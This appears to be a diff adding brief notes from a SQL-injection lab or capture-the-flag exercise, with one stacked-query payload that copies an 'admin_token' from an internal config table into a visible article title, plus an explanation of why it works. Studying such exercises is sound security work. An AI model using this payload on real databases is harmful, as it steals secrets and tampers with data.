@@ -1,0 +1,6 @@
+
+1)
+'; UPDATE articles SET title = (SELECT value FROM internal_config WHERE key = 'admin_token') WHERE id = 1; --
+
+update a field of the view and then see the result because there are two queries: the first is unsecure and the second is secure and 
+so we do not receive our result. So we use the first to modify a field of a visible element of the database
